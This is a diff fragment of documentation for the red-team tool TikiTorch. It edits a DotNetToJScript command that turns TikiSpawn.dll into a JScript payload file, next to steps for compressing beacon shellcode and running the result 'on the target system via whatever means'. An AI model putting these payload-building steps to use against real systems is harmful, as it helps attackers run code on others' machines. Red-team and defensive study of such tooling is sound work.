@@ -26,7 +26,7 @@ PS C:\> Get-CompressedShellcode -inFile D:\Payloads\beacon.bin | Out-File D:\Pay
 Convert `TikiSpawn.dll` into the desired format, e.g:
 
 ```
-C:\>D:\Tools\DotNetToJScript\DotNetToJScript\bin\Debug\DotNetToJScript.exe -l JScript -v Auto -c TikiSpawn D:\Tools\TikiTorch\TikiSpawn\bin\Release\TikiSpawn.dll
+C:\>D:\Tools\DotNetToJScript\DotNetToJScript\bin\Debug\DotNetToJScript.exe -l JScript -v Auto -c TikiSpawn -o D:\Payloads\TikiSpawn.js D:\Tools\TikiTorch\TikiSpawn\bin\Release\TikiSpawn.dll
 ```
 
 Then run the output on the target system via whatever means.
